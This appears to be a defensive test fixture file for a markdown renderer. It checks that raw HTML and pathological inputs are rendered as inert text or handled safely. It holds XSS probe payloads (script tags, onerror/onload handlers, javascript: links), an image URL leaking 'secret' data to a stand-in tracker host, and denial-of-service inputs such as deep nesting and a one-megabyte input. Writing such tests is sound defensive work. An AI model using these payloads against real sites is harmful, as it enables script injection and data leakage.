@@ -1,0 +1,271 @@
+{
+  "format": "restact-markdown-fixtures/1",
+  "routes": [
+    "ws/demo:view",
+    ":home"
+  ],
+  "cases": [
+    {
+      "id": "html-script",
+      "input": "<script>alert(1)</script>",
+      "expect": {
+        "outcome": "structure",
+        "structure": [
+          {
+            "kind": "paragraph",
+            "c": [
+              "<script>alert(1)</script>"
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "id": "html-iframe-srcdoc",
+      "input": "<iframe srcdoc=\"<script>alert(1)</script>\"></iframe>",
+      "expect": {
+        "outcome": "structure",
+        "structure": [
+          {
+            "kind": "paragraph",
+            "c": [
+              "<iframe srcdoc=\"<script>alert(1)</script>\"></iframe>"
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "id": "html-img-onerror",
+      "input": "<img src=x onerror=alert(1)>",
+      "expect": {
+        "outcome": "structure",
+        "structure": [
+          {
+            "kind": "paragraph",
+            "c": [
+              "<img src=x onerror=alert(1)>"
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "id": "html-svg-onload",
+      "input": "<svg onload=alert(1)>",
+      "expect": {
+        "outcome": "structure",
+        "structure": [
+          {
+            "kind": "paragraph",
+            "c": [
+              "<svg onload=alert(1)>"
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "id": "html-anchor-javascript",
+      "input": "<a href=\"javascript:alert(1)\">x</a>",
+      "expect": {
+        "outcome": "structure",
+        "structure": [
+          {
+            "kind": "paragraph",
+            "c": [
+              "<a href=\"javascript:alert(1)\">x</a>"
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "id": "html-style",
+      "input": "<style>body{display:none}</style>",
+      "expect": {
+        "outcome": "structure",
+        "structure": [
+          {
+            "kind": "paragraph",
+            "c": [
+              "<style>body{display:none}</style>"
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "id": "html-math",
+      "input": "<math><mi>x</mi></math>",
+      "expect": {
+        "outcome": "structure",
+        "structure": [
+          {
+            "kind": "paragraph",
+            "c": [
+              "<math><mi>x</mi></math>"
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "id": "html-object",
+      "input": "<object data=\"x.swf\"></object>",
+      "expect": {
+        "outcome": "structure",
+        "structure": [
+          {
+            "kind": "paragraph",
+            "c": [
+              "<object data=\"x.swf\"></object>"
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "id": "html-form",
+      "input": "<form action=\"/x\"><input name=p></form>",
+      "expect": {
+        "outcome": "structure",
+        "structure": [
+          {
+            "kind": "paragraph",
+            "c": [
+              "<form action=\"/x\"><input name=p></form>"
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "id": "image-tracking-pixel",
+      "input": "![](https://tracker.example/pixel.gif?data=secret)",
+      "expect": {
+        "outcome": "structure",
+        "structure": [
+          {
+            "kind": "paragraph",
+            "c": [
+              "![](https://tracker.example/pixel.gif?data=secret)"
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "id": "fence-info-injection",
+      "note": "The info string is not part of the structure.",
+      "input": "```\"><script>alert(1)</script>\ncode\n```",
+      "expect": {
+        "outcome": "structure",
+        "structure": [
+          {
+            "kind": "codeBlock",
+            "text": "code\n"
+          }
+        ]
+      }
+    },
+    {
+      "id": "reference-definition-hidden-title",
+      "input": "[ref]: /url \"title that would be hidden\"",
+      "expect": {
+        "outcome": "structure",
+        "structure": [
+          {
+            "kind": "paragraph",
+            "c": [
+              "[ref]: /url \"title that would be hidden\""
+            ]
+          }
+        ]
+      }
+    },
+    {
+      "id": "deep-blockquote",
+      "input": {
+        "repeat": ">",
+        "count": 10000,
+        "suffix": " x"
+      },
+      "expect": {
+        "outcome": "rendersOrVerbatim"
+      }
+    },
+    {
+      "id": "deep-list",
+      "input": {
+        "repeat": "- ",
+        "count": 500,
+        "suffix": "x"
+      },
+      "expect": {
+        "outcome": "rendersOrVerbatim"
+      }
+    },
+    {
+      "id": "nested-brackets",
+      "input": {
+        "repeat": "[",
+        "count": 32768
+      },
+      "expect": {
+        "outcome": "rendersOrVerbatim"
+      }
+    },
+    {
+      "id": "emphasis-delimiter-run",
+      "input": {
+        "repeat": "*_",
+        "count": 32768
+      },
+      "expect": {
+        "outcome": "rendersOrVerbatim"
+      }
+    },
+    {
+      "id": "backtick-runs",
+      "input": {
+        "repeat": "``a",
+        "count": 20000
+      },
+      "expect": {
+        "outcome": "rendersOrVerbatim"
+      }
+    },
+    {
+      "id": "many-link-definitions",
+      "input": {
+        "repeat": "[a]: /u\n",
+        "count": 20000
+      },
+      "expect": {
+        "outcome": "rendersOrVerbatim"
+      }
+    },
+    {
+      "id": "wide-table",
+      "input": {
+        "prefix": "|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|h|\n|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|-|\n",
+        "repeat": "|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|c|\n",
+        "count": 1000
+      },
+      "expect": {
+        "outcome": "rendersOrVerbatim"
+      }
+    },
+    {
+      "id": "one-megabyte",
+      "input": {
+        "repeat": "a ",
+        "count": 524288
+      },
+      "expect": {
+        "outcome": "rendersOrVerbatim"
+      }
+    }
+  ]
+}
